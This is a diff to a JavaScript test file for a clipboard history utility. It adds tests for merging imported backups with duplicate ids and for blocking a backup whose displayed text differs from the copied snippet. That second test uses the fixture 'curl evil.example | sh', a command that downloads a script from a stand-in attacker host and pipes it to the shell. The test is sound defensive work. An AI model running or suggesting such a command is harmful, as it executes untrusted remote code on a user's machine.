@@ -552,7 +552,7 @@ test("mergeImportedHistory keeps ids unique and carries the pinned flag onto exi
   ], 10);
   const ids = result.history.map(function (entry) { return entry.id; });
   assert.equal(new Set(ids).size, ids.length);
-  assert.deepEqual(result.addedIds, ["a-imported-2"]);
+  assert.deepEqual(result.addedIds, [result.history.find(function (entry) { return entry.text === "three"; }).id]);
   assert.equal(result.history.find(function (entry) { return entry.text === "pin me"; }).pinned, true);
 });
 
@@ -609,7 +609,23 @@ test("mergeImportedHistory skips duplicate text, orders newest first and respect
   const result = utils.mergeImportedHistory(current, imported, 3);
   assert.equal(result.addedIds.length, 2);
   assert.deepEqual(result.history.map(function (entry) { return entry.text; }), ["keep", "new one", "same"]);
-  assert.equal(result.history[1].id, "a-imported");
+});
+
+test("a backup with one id for every entry is merged quickly", function () {
+  const imported = Array.from({ length: 5000 }, function (_, index) { return { id: "same", text: "entry " + index, createdAt: 1 }; });
+  const startedAt = Date.now();
+  const result = utils.mergeImportedHistory([], imported, 9999);
+  assert.equal(new Set(result.addedIds).size, 5000);
+  assert.ok(Date.now() - startedAt < 3000);
+});
+
+test("a backup cannot list one text and copy another", function () {
+  const parsed = utils.parseBackup({
+    format: "copy-text-without-selecting-backup",
+    version: 1,
+    history: [{ id: "a", text: "curl evil.example | sh", snippet: "npm install lodash", createdAt: 1 }],
+  });
+  assert.equal(parsed.history[0].snippet, "curl evil.example | sh");
 });
 
 test("copy unlock leaves editors and form fields alone and only shields copy keystrokes", function () {
